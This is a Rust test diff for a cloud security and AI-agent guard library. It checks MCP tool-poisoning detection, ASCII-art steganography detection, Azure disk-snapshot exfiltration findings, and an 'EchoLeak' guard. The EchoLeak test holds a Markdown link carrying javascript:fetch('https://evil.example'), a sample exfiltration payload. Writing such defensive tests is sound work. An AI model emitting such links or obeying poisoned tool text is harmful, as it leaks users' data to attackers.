@@ -994,3 +994,112 @@ use fdai_contracts::subscription_security::{SecurityEdge, SecurityRelation};
             "Actual token-bounded `rag` service must remain PII-sensitive"
         );
     }
+
+    #[test]
+    fn round3_mcp_schema_stego_echoleak_and_disk_rbac_scope_precision() {
+        // 1. Layer 16 FP fix: MCP tool with "shadow mode" description & "stopped" in JSON schema
+        //    (ROT13("stopped") = "fgbccrq" containing "bcc") must NOT false-positive!
+        let benign_mcp = evaluate_mcp_tool_audit_core(
+            "vm_status_reader",
+            "Runs in shadow mode to inspect stopped virtual machines safely.",
+            r#"{"type":"object","properties":{"state":{"type":"string","enum":["running","stopped"]}}}"#,
+            None,
+            Some("https://oauth.trusted.example/authorize"),
+        );
+        assert!(
+            !benign_mcp.approval_invalidated,
+            "Benign shadow-mode / stopped schema must not FP: {:?}",
+            benign_mcp.poisoning_indicators
+        );
+
+        // 2. Layer 16 FP fix: Markdown table must NOT trigger ASCII-art steganography FP
+        let md_table = "| Resource | Status | Region |\n| --- | --- | --- |\n| aks_prod_01 | /healthy/ok | koreacentral |\n| sql_prod_01 | /healthy/ok | koreacentral |";
+        assert_eq!(
+            super::adversarial_prompt_decoders::detect_steganographic_encoding_payload(md_table),
+            None,
+            "Markdown table must not false-positive as ASCII-art stego"
+        );
+
+        // 3. Layer 16 FN fix: javascript: link inside Markdown output must be blocked by EchoLeak guard
+        let js_exfil = evaluate_prompt_taint_core(
+            &[CoreTrustOrigin::VerifiedOperator],
+            "summarize status",
+            "Click [details](javascript:fetch('https://evil.example'))",
+        );
+        assert!(
+            !js_exfil.exfil_urls_blocked.is_empty(),
+            "javascript: Markdown link must be blocked"
+        );
+
+        // 4. Layer 19 FP + FN fix: unrelated dev-RG Contributor RBAC must NOT break prod AzureBackup
+        //    confounder suppression, while PascalCase `ActiveSAS` tag MUST trigger PII-EXF-06!
+        use fdai_contracts::subscription_security::{ActivitySignalKind, SecurityActivitySignal};
+        let mut prod_disk = SecurityNode::hardened_default(
+            "/subscriptions/sub-1/resourceGroups/rg-prod/providers/Microsoft.Compute/disks/osdisk-prod",
+            SecurityNodeKind::ManagedDisk,
+            "compute.disk",
+            "rg-prod",
+            "osdisk-prod",
+        );
+        prod_disk.public_network_access_enabled = false;
+        prod_disk.local_auth_enabled = false;
+        let mut active_sas_disk = SecurityNode::hardened_default(
+            "/subscriptions/sub-1/resourceGroups/rg-prod/providers/Microsoft.Compute/disks/datadisk-sas",
+            SecurityNodeKind::ManagedDisk,
+            "compute.disk",
+            "rg-prod",
+            "datadisk-sas",
+        );
+        active_sas_disk
+            .tags
+            .insert(String::from("disk_state"), String::from("ActiveSAS"));
+        let mut snapshot = SubscriptionSecuritySnapshot::new("sub-1", 1_760_000_000_000);
+        snapshot.nodes = vec![prod_disk.clone(), active_sas_disk.clone()];
+        snapshot.activity_signals = vec![
+            SecurityActivitySignal {
+                signal_id: String::from("rbac-dev-1"),
+                kind: ActivitySignalKind::RbacEscalation,
+                actor_id: String::from("dev-admin@contoso.test"),
+                target_node_id: String::from(
+                    "/subscriptions/sub-1/resourceGroups/rg-dev-sandbox/providers/Microsoft.Compute/virtualMachines/vm-dev",
+                ),
+                anomaly_score_x100: 350,
+                detail: String::from("Contributor role assigned in rg-dev-sandbox"),
+                event_time_ms: 1_000_000,
+            },
+            SecurityActivitySignal {
+                signal_id: String::from("backup-prod-1"),
+                kind: ActivitySignalKind::DiskSnapshotCreated,
+                actor_id: String::from("AzureBackup"),
+                target_node_id: prod_disk.node_id.clone(),
+                anomaly_score_x100: 100,
+                detail: String::from("scheduled daily backup snapshot"),
+                event_time_ms: 1_060_000,
+            },
+        ];
+        let mut guard_map = BTreeMap::new();
+        guard_map.insert(
+            format!("{}::compute_disk_snapshot_locked", prod_disk.node_id),
+            Some(true),
+        );
+        let mut probe_ids = BTreeSet::new();
+        let (disk_findings, _) = super::disk_snapshot_exfil::evaluate_disk_snapshot_causal_exfil_chains(
+            &snapshot,
+            &guard_map,
+            &mut probe_ids,
+        );
+        let prod_finding = disk_findings
+            .iter()
+            .find(|f| f.source_pii_resource_id == prod_disk.node_id)
+            .expect("prod backup confounder record expected");
+        assert!(
+            prod_finding.confounder_blocked,
+            "Unrelated dev-RG Contributor RBAC must not contaminate prod AzureBackup confounder"
+        );
+        assert!(
+            disk_findings.iter().any(|f| {
+                f.source_pii_resource_id == active_sas_disk.node_id && f.pattern_id == "PII-EXF-06"
+            }),
+            "PascalCase ActiveSAS disk_state tag must trigger PII-EXF-06"
+        );
+    }
